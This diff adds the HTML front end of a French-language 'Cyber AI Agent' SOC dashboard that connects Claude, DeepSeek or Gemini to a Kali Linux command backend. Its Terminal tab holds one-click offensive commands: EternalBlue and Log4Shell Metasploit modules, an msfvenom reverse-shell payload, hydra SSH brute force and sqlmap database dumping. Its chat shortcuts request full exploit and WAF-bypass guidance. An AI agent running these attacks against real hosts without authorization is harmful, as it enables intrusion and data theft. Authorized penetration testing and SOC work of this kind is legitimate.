@@ -1,0 +1,359 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Cyber AI Agent — SOC Dashboard</title>
+<link href="https://fonts.googleapis.com/css2?family=Syne:wght@400;700;800&family=DM+Mono:wght@400;500&family=Outfit:wght@300;400;500;600&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="style.css">
+</head>
+<body>
+
+<!-- API MODAL -->
+<div class="modal" id="apiModal">
+  <div class="mbox">
+    <h2>⚙️ CONFIGURATION API</h2>
+    <div class="mfld"><label>BACKEND URL (FastAPI Kali)</label><input id="apiUrl" value="http://localhost:8000" placeholder="http://localhost:8000"></div>
+    <div class="mfld"><label>🟣 CLAUDE API KEY</label><input type="password" id="claudeKey" placeholder="sk-ant-..."></div>
+    <div class="mfld"><label>🔵 DEEPSEEK API KEY</label><input type="password" id="deepseekKey" placeholder="sk-..."></div>
+    <div class="mfld"><label>🟡 GEMINI API KEY</label><input type="password" id="geminiKey" placeholder="AIza..."></div>
+    <div class="mfld"><label>MODÈLE AI ACTIF</label>
+      <select id="modelSel">
+        <option value="claude">🟣 Claude Sonnet (Anthropic)</option>
+        <option value="deepseek">🔵 DeepSeek Chat</option>
+        <option value="gemini">🟡 Google Gemini Pro</option>
+      </select>
+    </div>
+    <div id="connStatus" class="conn-status">⚙️ Configurez le backend Kali Linux pour activer toutes les fonctionnalités</div>
+    <div class="mbtns">
+      <button class="btn danger" onclick="saveConfig()">💾 SAUVEGARDER</button>
+      <button class="btn ghost" onclick="testConnection()">🔗 TESTER</button>
+      <button class="btn ghost" onclick="closeModal()">FERMER</button>
+    </div>
+  </div>
+</div>
+
+<div class="app">
+<!-- ── HEADER ── -->
+<header>
+  <a class="logo" href="#">
+    <div class="logo-mark"><svg viewBox="0 0 30 30" fill="none"><polygon points="15,2 28,25 2,25" stroke="#00f0c8" stroke-width="1.5" fill="none"/><circle cx="15" cy="18" r="4" fill="#00f0c8" opacity=".8"/><line x1="15" y1="6" x2="15" y2="14" stroke="#ff2255" stroke-width="1.5"/></svg></div>
+    <div><div class="logo-text"><span class="r">CYBER</span><span class="b">AI</span></div><div class="logo-sub">SOC PLATFORM v3.0</div></div>
+  </a>
+  <div class="h-pills">
+    <div class="pill"><div class="pdot r"></div>THREAT: HIGH</div>
+    <div class="pill"><div class="pdot b"></div>SOC: LIVE</div>
+    <div class="pill"><div class="pdot g"></div>AI: ONLINE</div>
+    <div class="pill"><div class="pdot p"></div>KALI: READY</div>
+  </div>
+  <div class="h-models">
+    <div class="mchip c on" id="chip-c" onclick="setModel('claude')">🟣 CLAUDE</div>
+    <div class="mchip d" id="chip-d" onclick="setModel('deepseek')">🔵 DEEPSEEK</div>
+    <div class="mchip g" id="chip-g" onclick="setModel('gemini')">🟡 GEMINI</div>
+  </div>
+  <div class="h-right">
+    <div class="team-sw"><button class="tsw red on" id="tsw-r" onclick="setTeam('red')">🔴 RED</button><button class="tsw blue" id="tsw-b" onclick="setTeam('blue')">🔵 BLUE</button></div>
+    <div class="hclock" id="clock">--:--:--</div>
+    <button class="btn ghost" onclick="openModal()">⚙️ API</button>
+  </div>
+</header>
+
+<!-- ── SIDEBAR ── -->
+<nav class="sidebar">
+  <div class="ns">SOC OVERVIEW</div>
+  <div class="ni on" onclick="showTab('dashboard')"><span class="ic">📊</span>Dashboard<span class="nbadge d">7</span></div>
+  <div class="ni" onclick="showTab('siem')"><span class="ic">📡</span>SIEM Live<span class="nbadge d">23</span></div>
+  <div class="ni" onclick="showTab('alerts')"><span class="ic">🚨</span>Alertes<span class="nbadge d" id="alert-count">12</span></div>
+  <div class="ni" onclick="showTab('network')"><span class="ic">🌐</span>Network Map<span class="nbadge w">4</span></div>
+  <div class="ndiv"></div>
+  <div class="ns">🔴 RED TEAM</div>
+  <div class="ni ri" onclick="showTab('recon')"><span class="ic">🔍</span>Reconnaissance</div>
+  <div class="ni ri" onclick="showTab('pentest')"><span class="ic">⚔️</span>Terminal Kali</div>
+  <div class="ni ri" onclick="showTab('exploit')"><span class="ic">💥</span>Exploit DB<span class="nbadge d">NEW</span></div>
+  <div class="ni ri" onclick="showTab('payload')"><span class="ic">🎯</span>Payload/C2</div>
+  <div class="ni ri" onclick="showTab('web')"><span class="ic">🌐</span>Web Attacks</div>
+  <div class="ndiv"></div>
+  <div class="ns">🔵 BLUE TEAM</div>
+  <div class="ni" onclick="showTab('defense')"><span class="ic">🛡️</span>Défense Active</div>
+  <div class="ni" onclick="showTab('forensic')"><span class="ic">🔬</span>Forensique</div>
+  <div class="ni" onclick="showTab('threat')"><span class="ic">🕵️</span>Threat Intel<span class="nbadge i">LIVE</span></div>
+  <div class="ni" onclick="showTab('ir')"><span class="ic">⚡</span>Incident Response</div>
+  <div class="ni" onclick="showTab('rules')"><span class="ic">⚖️</span>SOC Rules Engine</div>
+  <div class="ndiv"></div>
+  <div class="ns">🧠 AI & REPORTING</div>
+  <div class="ni" onclick="showTab('learning')"><span class="ic">📚</span>Auto-Learning<span class="nbadge ok">LIVE</span></div>
+  <div class="ni" onclick="generateReport()"><span class="ic">📄</span>Rapport PDF</div>
+  <div class="ndiv"></div>
+  <div class="kbox">
+    <div class="kt">⚡ KALI TOOLS STATUS</div>
+    <div class="kg" id="kaliTools">
+      <div class="ktool active" onclick="launchKali('nmap')">nmap</div>
+      <div class="ktool" id="kt-msf" onclick="launchKali('metasploit')">msf</div>
+      <div class="ktool" onclick="launchKali('nikto')">nikto</div>
+      <div class="ktool" onclick="launchKali('sqlmap')">sqlmap</div>
+      <div class="ktool" onclick="launchKali('hydra')">hydra</div>
+      <div class="ktool" onclick="launchKali('gobuster')">gobuster</div>
+      <div class="ktool" onclick="launchKali('hashcat')">hashcat</div>
+      <div class="ktool" onclick="launchKali('john')">john</div>
+    </div>
+  </div>
+  <div class="brain">
+    <div class="brain-t">🧠 AI BRAIN</div>
+    <div class="bs"><span>Learning</span><span style="color:var(--purple)">0%</span></div>
+    <div class="bb"><div class="bf" style="width:0%;background:linear-gradient(90deg,var(--purple),var(--cyan))"></div></div>
+    <div class="bs"><span>CVE Index</span><span style="color:var(--red)">0%</span></div>
+    <div class="bb"><div class="bf" style="width:0%;background:linear-gradient(90deg,var(--red),var(--orange))"></div></div>
+    <div class="bs"><span>Threat Intel</span><span style="color:var(--green)">0%</span></div>
+    <div class="bb"><div class="bf" style="width:0%;background:linear-gradient(90deg,var(--green),var(--cyan))"></div></div>
+    <div style="font-family:var(--mono);font-size:8px;color:var(--dim);margin-top:4px">NVD·ExploitDB·Shodan·VT<br>Sync: <span id="next-sync" style="color:var(--cyan)">15min</span></div>
+  </div>
+</nav>
+
+<!-- ── MAIN ── -->
+<main class="main">
+  <div class="tabs">
+    <div class="tab on" id="tab-dashboard" onclick="showTab('dashboard')">📊 DASHBOARD</div>
+    <div class="tab rt" id="tab-recon" onclick="showTab('recon')">🔍 RECON</div>
+    <div class="tab rt" id="tab-pentest" onclick="showTab('pentest')">⚔️ TERMINAL</div>
+    <div class="tab rt" id="tab-exploit" onclick="showTab('exploit')">💥 EXPLOIT</div>
+    <div class="tab" id="tab-threat" onclick="showTab('threat')">🕵️ THREAT</div>
+    <div class="tab" id="tab-siem" onclick="showTab('siem')">📡 SIEM</div>
+    <div class="tab" id="tab-learning" onclick="showTab('learning')">🧠 AI LEARN</div>
+  </div>
+
+  <!-- DASHBOARD -->
+  <div class="tc on" id="content-dashboard">
+    <div class="api-bar" id="apiBar" onclick="openModal()">⚠️ Backend non connecté — Mode démo. Cliquez pour configurer le backend Kali Linux (localhost:8000)</div>
+    <div class="mrow">
+      <div class="mcard r" onclick="showTab('alerts')"><div class="mv r" id="m-threats">0</div><div class="ml">MENACES ACTIVES</div><div class="mc u"></div></div>
+      <div class="mcard b"><div class="mv b" id="m-hosts">0</div><div class="ml">HOSTS SURVEILLÉS</div><div class="mc d"></div></div>
+      <div class="mcard g"><div class="mv g" id="m-blocked">0</div><div class="ml">ATTAQUES BLOQUÉES</div><div class="mc d"></div></div>
+      <div class="mcard o"><div class="mv o" id="m-cve">0</div><div class="ml">CVE ANALYSÉES</div><div class="mc u"></div></div>
+    </div>
+    <div class="g2">
+      <div class="panel">
+        <div class="ph"><span>🚨</span><span class="pt" style="color:var(--red)">ALERTES CRITIQUES</span><button class="sa" style="margin-left:4px" onclick="loadAlerts()">🔄 ACTUALISER</button></div>
+        <div class="pb"><div class="alist" id="alertsList">
+        </div></div>
+      </div>
+      <div class="panel">
+        <div class="ph"><span>🌐</span><span class="pt">NETWORK MAP (HOSTS DECOUVERTS)</span></div>
+        <div class="pb">
+          <div class="netmap" id="netmap-container" style="overflow:auto;padding:10px;">
+          </div>
+        </div>
+      </div>
+    </div>
+    <div class="g2" style="margin-top:8px">
+      <div class="panel"><div class="ph"><span>📡</span><span class="pt">SIEM — 24H</span></div><div class="pb"><div class="schart" id="siemChart"></div></div></div>
+      <div class="panel"><div class="ph"><span>⏱️</span><span class="pt">TIMELINE LIVE</span></div><div class="pb"><div class="tline" id="timeline">
+        <div class="tli"><span class="ttm">SYS</span><span class="tcnt">Attente d'évènements...</span></div>
+      </div></div></div>
+    </div>
+  </div>
+
+  <!-- RECON / NMAP -->
+  <div class="tc" id="content-recon">
+    <div class="panel" style="margin-bottom:8px">
+      <div class="ph"><span>🎯</span><span class="pt" style="color:var(--red)">RECONNAISSANCE — NMAP KALI LINUX</span></div>
+      <div class="pb">
+        <div style="display:flex;gap:7px;margin-bottom:7px;flex-wrap:wrap">
+          <input id="target-in" type="text" placeholder="192.168.1.0/24 ou domaine.com" style="flex:1;min-width:180px;background:var(--deep);border:1px solid var(--border);color:var(--text);padding:6px 9px;font-family:var(--mono);font-size:10px;outline:none;border-radius:2px">
+          <select id="scan-type" style="background:var(--deep);border:1px solid var(--border);color:var(--text);padding:6px;font-family:var(--mono);font-size:10px;outline:none;border-radius:2px">
+            <option value="quick">Quick (-F -T4)</option>
+            <option value="full">Full (-A -sV -sC)</option>
+            <option value="stealth">Stealth (-sS -T2)</option>
+            <option value="vuln">Vuln (--script vuln)</option>
+            <option value="web">Web (--script http-vuln*)</option>
+            <option value="smb">SMB (--script smb-vuln*)</option>
+          </select>
+          <button class="btn danger" onclick="runNmap()" id="scan-btn">⚡ SCAN NMAP</button>
+          <button class="btn ghost" onclick="runNikto()">🌐 NIKTO</button>
+          <button class="btn ghost" onclick="runSQLmap()">💉 SQLMAP</button>
+          <button class="btn ghost" onclick="runGobuster()">📂 GOBUSTER</button>
+          <button class="btn ghost" onclick="runWhatWeb()">🕵️ WHATWEB</button>
+        </div>
+        <div class="term" id="recon-term">
+          <div class="tl tdm">Kali Linux — Nmap scan terminal prêt</div>
+          <div class="tl tdm">Entrez une cible et choisissez le type de scan</div>
+        </div>
+        <div class="tbar"><span class="tprompt">root@kali:~#</span><input class="tinp" id="term-in" placeholder="nmap, nikto, whatweb, gobuster, dig, whois..." onkeydown="if(event.key==='Enter')runTerm('recon')"><button class="trun" id="term-btn" onclick="runTerm('recon')">▶ RUN</button></div>
+      </div>
+    </div>
+    <div class="g2">
+      <div class="panel"><div class="ph"><span>🔓</span><span class="pt" style="color:var(--red)">PORTS DÉCOUVERTS</span></div><div class="pb" id="ports-panel"><span class="tdm">Lancez un scan Nmap...</span></div></div>
+      <div class="panel"><div class="ph"><span>🖥️</span><span class="pt">OS & SERVICES</span></div><div class="pb" id="os-panel"><span class="tdm">Résultats OS fingerprinting...</span></div></div>
+    </div>
+  </div>
+
+  <!-- PENTEST TERMINAL -->
+  <div class="tc" id="content-pentest">
+    <div class="panel" style="margin-bottom:8px">
+      <div class="ph"><span>💻</span><span class="pt">KALI LINUX — TERMINAL PENTEST RÉEL</span><span style="margin-left:auto;font-family:var(--mono);font-size:8px;color:var(--green)">● API BACKEND REQUIS</span></div>
+      <div class="pb">
+        <div class="term" id="pentest-term" style="height:300px">
+          <div class="tl"><span class="tc2">┌──(root㉿kali)-[~]</span></div>
+          <div class="tl"><span class="tc2">└─#</span> <span class="twh">CyberAI Agent Terminal — Kali Linux Edition</span></div>
+          <div class="tl tdm">═══════════════════════════════════════════════════</div>
+          <div class="tl"><span class="tc2">[*]</span> Backend: <span id="backend-status-term" style="color:var(--orange)">Non connecté</span></div>
+          <div class="tl"><span class="tc2">[*]</span> Outils disponibles: nmap · metasploit · nikto · sqlmap · hydra · gobuster · hashcat</div>
+          <div class="tl"><span class="tg">[+]</span> AI analyse et guide en temps réel</div>
+          <div class="tl tdm"> </div>
+          <div class="tl"><span class="tc2">┌──(root㉿kali)-[~]</span></div>
+          <div class="tl"><span class="tc2">└─#</span> <span class="cur"></span></div>
+        </div>
+        <div class="tbar" style="margin-top:7px"><span class="tprompt">root@kali:~#</span><input class="tinp" id="pentest-in" placeholder="Commande Kali Linux... (ex: nmap -sV 192.168.1.1)" onkeydown="if(event.key==='Enter')runTerm('pentest')"><button class="trun" id="pentest-btn" onclick="runTerm('pentest')">▶ EXEC</button></div>
+      </div>
+    </div>
+    <div class="g3">
+      <div class="panel"><div class="ph"><span>🗺️</span><span class="pt">NMAP</span></div><div class="pb" style="display:flex;flex-direction:column;gap:3px">
+        <div class="ktool" style="text-align:left" onclick="injectCmd('nmap -sV -sC -O 192.168.1.1')">nmap -sV -sC -O TARGET</div>
+        <div class="ktool" style="text-align:left" onclick="injectCmd('nmap --script vuln -T4 192.168.1.1')">nmap --script vuln TARGET</div>
+        <div class="ktool" style="text-align:left" onclick="injectCmd('nmap -sS -p- --min-rate 5000 192.168.1.1')">nmap stealth full scan</div>
+        <div class="ktool" style="text-align:left" onclick="injectCmd('nmap -sU --top-ports 200 -T4 192.168.1.1')">nmap UDP top 200</div>
+        <div class="ktool" style="text-align:left" onclick="injectCmd('nmap -p 80,443 --script http-vuln*,http-enum 192.168.1.1')">nmap HTTP vuln scan</div>
+      </div></div>
+      <div class="panel"><div class="ph"><span>💣</span><span class="pt" style="color:var(--red)">METASPLOIT</span></div><div class="pb" style="display:flex;flex-direction:column;gap:3px">
+        <div class="ktool" style="text-align:left" onclick="injectCmd('msfconsole -q')">msfconsole -q</div>
+        <div class="ktool" style="text-align:left" onclick="injectCmd('use exploit/windows/smb/ms17_010_eternalblue')">EternalBlue MS17-010</div>
+        <div class="ktool" style="text-align:left" onclick="injectCmd('use exploit/multi/http/log4shell_header_injection')">Log4Shell exploit</div>
+        <div class="ktool" style="text-align:left" onclick="injectCmd('msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=tun0 LPORT=4444 -f elf -o shell.elf')">msfvenom payload</div>
+        <div class="ktool" style="text-align:left" onclick="injectCmd('use post/multi/recon/local_exploit_suggester')">local privesc suggester</div>
+      </div></div>
+      <div class="panel"><div class="ph"><span>🌐</span><span class="pt">WEB ATTACKS</span></div><div class="pb" style="display:flex;flex-direction:column;gap:3px">
+        <div class="ktool" style="text-align:left" onclick="injectCmd('nikto -h http://192.168.1.1 -Tuning 13')">nikto full web scan</div>
+        <div class="ktool" style="text-align:left" onclick="injectCmd('sqlmap -u &quot;http://target/?id=1&quot; --dbs --batch')">sqlmap dump DBs</div>
+        <div class="ktool" style="text-align:left" onclick="injectCmd('gobuster dir -u http://target -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -t 30')">gobuster dir fuzz</div>
+        <div class="ktool" style="text-align:left" onclick="injectCmd('hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://192.168.1.1 -t 4 -f')">hydra ssh brute</div>
+        <div class="ktool" style="text-align:left" onclick="injectCmd('wpscan --url http://target.com --enumerate u,p,t,cb,dbe')">wpscan WordPress</div>
+      </div></div>
+    </div>
+  </div>
+
+  <!-- EXPLOIT DB -->
+  <div class="tc" id="content-exploit">
+    <div style="display:flex;align-items:center;justify-content:space-between;margin-bottom:8px">
+      <span style="font-family:var(--ui);font-size:12px;font-weight:700;color:var(--red)">💥 EXPLOIT DATABASE — CVE LIVE NVD</span>
+      <div style="display:flex;gap:5px">
+        <button class="sa" onclick="loadCVEFeed()">🔄 SYNC NVD</button>
+        <button class="sa" onclick="qc('Quels sont les 10 exploits Kali Linux les plus efficaces en 2024 avec commandes Metasploit complètes')">🤖 AI TOP 10</button>
+      </div>
+    </div>
+    <div class="excards" id="exploit-list"></div>
+  </div>
+
+  <!-- THREAT INTEL -->
+  <div class="tc" id="content-threat">
+    <div style="display:flex;align-items:center;justify-content:space-between;margin-bottom:8px">
+      <span style="font-family:var(--ui);font-size:12px;font-weight:700">🕵️ THREAT INTELLIGENCE — IOC DATABASE</span>
+      <div style="display:flex;gap:5px">
+        <input id="ioc-input" type="text" placeholder="IP, Domaine ou Hash..." style="background:var(--deep);border:1px solid var(--border);color:var(--text);padding:4px 8px;font-family:var(--mono);font-size:10px;outline:none;border-radius:2px">
+        <button class="sa" onclick="checkIOC()">🔍 ANALYSER VIA VIRUSTOTAL</button>
+      </div>
+    </div>
+    <div class="iocl" id="ioc-list"></div>
+  </div>
+
+  <!-- SIEM -->
+  <div class="tc" id="content-siem">
+    <div class="mrow">
+      <div class="mcard r"><div class="mv r" id="eps">0</div><div class="ml">EVENTS/SEC</div></div>
+      <div class="mcard b"><div class="mv b" id="eps-day">0</div><div class="ml">EVENTS/JOUR</div></div>
+      <div class="mcard g"><div class="mv g" id="uptime-soc">0%</div><div class="ml">UPTIME SOC</div></div>
+      <div class="mcard o"><div class="mv o" id="latence">0ms</div><div class="ml">LATENCE</div></div>
+    </div>
+    <div class="panel">
+      <div class="ph"><span>📜</span><span class="pt">LOG STREAM LIVE</span><button class="sa" onclick="analyzeLog()">🤖 ANALYSER LOG</button></div>
+      <div class="pb"><div class="term" id="siem-log" style="height:380px"><div class="tl tdm">[SIEM] Initialisation flux événements...</div></div></div>
+    </div>
+  </div>
+
+  <!-- AI LEARNING -->
+  <div class="tc" id="content-learning">
+    <div style="font-family:var(--ui);font-size:12px;font-weight:700;color:var(--purple);margin-bottom:8px">🧠 AI AUTO-APPRENTISSAGE — CYBER INTELLIGENCE ENGINE</div>
+    <div class="lgrid">
+      <div class="lcard">
+        <h4>📡 SOURCES D'APPRENTISSAGE</h4>
+        <div class="lprog"><div class="lpl"><span>NVD (NIST)</span><span>0%</span></div><div class="lpb"><div class="lpf" style="width:0%;background:linear-gradient(90deg,var(--red),var(--orange))"></div></div></div>
+        <div class="lprog"><div class="lpl"><span>ExploitDB</span><span>0%</span></div><div class="lpb"><div class="lpf" style="width:0%;background:linear-gradient(90deg,var(--orange),var(--gold))"></div></div></div>
+        <div class="lprog"><div class="lpl"><span>MITRE ATT&amp;CK</span><span>0%</span></div><div class="lpb"><div class="lpf" style="width:0%;background:linear-gradient(90deg,var(--purple),var(--cyan))"></div></div></div>
+        <div class="lprog"><div class="lpl"><span>Shodan IOC</span><span>0%</span></div><div class="lpb"><div class="lpf" style="width:0%;background:linear-gradient(90deg,var(--cyan),var(--green))"></div></div></div>
+        <div class="lprog"><div class="lpl"><span>VirusTotal</span><span>0%</span></div><div class="lpb"><div class="lpf" style="width:0%;background:linear-gradient(90deg,var(--green),var(--cyan))"></div></div></div>
+      </div>
+      <div class="lcard">
+        <h4>🐛 CVE RÉCENTES AUTO-INDEXÉES</h4>
+        <div class="cve-row"><span style="color:var(--dim)">En attente de synchronisation...</span></div>
+      </div>
+      <div class="lcard">
+        <h4>🎯 MITRE ATT&amp;CK</h4>
+        <div class="cve-row"><span style="color:var(--dim)">En attente d'apprentissage...</span></div>
+      </div>
+      <div class="lcard">
+        <h4>📊 STATISTIQUES AI</h4>
+        <div style="font-family:var(--mono);font-size:10px;display:flex;flex-direction:column;gap:6px">
+          <div style="display:flex;justify-content:space-between"><span style="color:var(--dim)">CVE indexées</span><span style="color:var(--red)" id="stat-cve">0</span></div>
+          <div style="display:flex;justify-content:space-between"><span style="color:var(--dim)">Exploits appris</span><span style="color:var(--orange)" id="stat-expl">0</span></div>
+          <div style="display:flex;justify-content:space-between"><span style="color:var(--dim)">IOC blacklistés</span><span style="color:var(--cyan)" id="stat-ioc">0</span></div>
+          <div style="display:flex;justify-content:space-between"><span style="color:var(--dim)">Précision ML</span><span style="color:var(--gold)">N/A</span></div>
+          <div style="display:flex;justify-content:space-between"><span style="color:var(--dim)">Faux positifs</span><span style="color:var(--green)">N/A</span></div>
+          <div style="display:flex;justify-content:space-between"><span style="color:var(--dim)">Backend Kali</span><span id="backend-ml" style="color:var(--orange)">Non connecté</span></div>
+        </div>
+      </div>
+    </div>
+    <div class="panel" style="margin-top:8px">
+      <div class="ph"><span>🤖</span><span class="pt" style="color:var(--purple)">AI LEARNING LOG — TEMPS RÉEL</span></div>
+      <div class="pb"><div class="term" id="learn-log" style="height:160px"><div class="tl tdm">[AI] Initialisation moteur apprentissage...</div></div></div>
+    </div>
+  </div>
+
+</main>
+
+<!-- CHAT PANEL -->
+<div class="cpanel">
+  <div class="chdr">
+    <div class="ctit">🤖 CYBER AI AGENT</div>
+    <div class="csub">SOC ANALYST · RED & BLUE TEAM · <span id="model-lbl" style="color:var(--purple)">CLAUDE</span></div>
+  </div>
+  <div class="cmod">
+    <button class="cmb on c" id="cm-c" onclick="setModel('claude')">🟣 CLAUDE</button>
+    <button class="cmb d" id="cm-d" onclick="setModel('deepseek')">🔵 DEEPSEEK</button>
+    <button class="cmb g" id="cm-g" onclick="setModel('gemini')">🟡 GEMINI</button>
+  </div>
+  <div class="cmsgs" id="cmsgs">
+    <div class="msg"><div class="mav ai">🤖</div>
+      <div class="mbub ai">
+        <div class="mlbl c">● CYBERAI AGENT — SOC PLATFORM v3.0</div>
+        Bonjour ! Je suis CyberAI Agent.<br><br>
+        🔴 <strong>RED TEAM</strong> : scan, exploit, Kali Linux, Metasploit, payloads, C2<br>
+        🔵 <strong>BLUE TEAM</strong> : SOC, SIEM, forensique, hardening, règles IDS<br>
+        🧠 <strong>AI LEARNING</strong> : CVE auto-indexées en temps réel<br><br>
+        <strong>Backend Kali</strong> : configurez ⚙️ API pour exécuter les vrais outils<br><br>
+        Demandez-moi n'importe quoi !
+      </div>
+    </div>
+  </div>
+  <div class="qcmds">
+    <div class="qtit">⚡ COMMANDES RAPIDES</div>
+    <div class="qg">
+      <div class="qb r" onclick="qc('Lance un scan Nmap complet -A -sV sur 192.168.1.0/24 et identifie toutes les vulnérabilités exploitables avec Metasploit')">🔍 Scan réseau</div>
+      <div class="qb r" onclick="qc('Analyse les CVE critiques 2024, donne les exploits Kali disponibles avec commandes Metasploit complètes et options')">💥 CVE critiques</div>
+      <div class="qb" onclick="qc('Analyse les alertes SOC actives, classe par MITRE ATT&CK, et donne le plan de réponse aux incidents complet avec commandes')">🚨 Analyser alertes</div>
+      <div class="qb" onclick="qc('Guide complet hardening Linux Ubuntu/Debian : commandes iptables, fail2ban, SSH sécurisé, audit Lynis, Suricata IDS')">🛡️ Hardening Linux</div>
+      <div class="qb r" onclick="qc('Guide complet Metasploit : msfconsole, chercher exploits, configurer payload reverse_tcp, obtenir meterpreter, post-exploitation')">💣 Guide Metasploit</div>
+      <div class="qb" onclick="qc('Génère règles Suricata/Snort pour détecter SQLi, XSS, bruteforce SSH, port scan Nmap, exfiltration DNS')">📡 Règles Suricata</div>
+      <div class="qb r" onclick="qc('Comment utiliser sqlmap pour détecter et exploiter une injection SQL, avec bypass WAF et options avancées')">💉 SQLmap guide</div>
+      <div class="qb" onclick="qc('Procédure complète de réponse aux incidents : containment, éradication, recovery, forensique, timeline attaque')">⚡ Plan IR complet</div>
+    </div>
+  </div>
+  <div class="cinp-area">
+    <div class="ciwrap">
+      <textarea class="ciinp" id="ci-inp" placeholder="Demandez une analyse, un scan, un exploit, une défense..." rows="2" onkeydown="ckd(event)"></textarea>
+      <button class="csend" id="send-btn" onclick="sendChat()">➤</button>
+    </div>
+  </div>
+</div>
+</div>
+
+<script src="app.js"></script>
+</body>
+</html>
